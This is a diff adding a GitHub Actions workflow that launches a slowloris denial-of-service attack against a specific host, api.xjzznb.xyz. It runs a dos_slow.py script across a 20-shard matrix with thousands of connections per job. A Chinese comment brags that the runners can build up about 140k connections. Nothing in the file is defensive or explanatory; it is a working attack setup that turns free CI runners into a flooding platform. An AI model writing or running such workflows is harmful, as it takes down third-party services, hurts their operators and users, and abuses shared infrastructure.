@@ -1,0 +1,25 @@
+name: slowall
+
+# 全 5 路 slowloris: 单 runner 日志证明可累积到 ~28k 条连接 (560s), 5 路合计 ~140k
+on:
+  workflow_dispatch:
+    inputs:
+      duration:
+        default: "560"
+      conns:
+        default: "6000"
+
+jobs:
+  slow:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    strategy:
+      fail-fast: false
+      max-parallel: 5
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
+    steps:
+      - uses: actions/checkout@v4
+      - name: slowloris
+        run: |
+          python3 dos_slow.py --host api.xjzznb.xyz --port 80 --conns "${{ inputs.conns }}" --duration "${{ inputs.duration }}" --drip 8
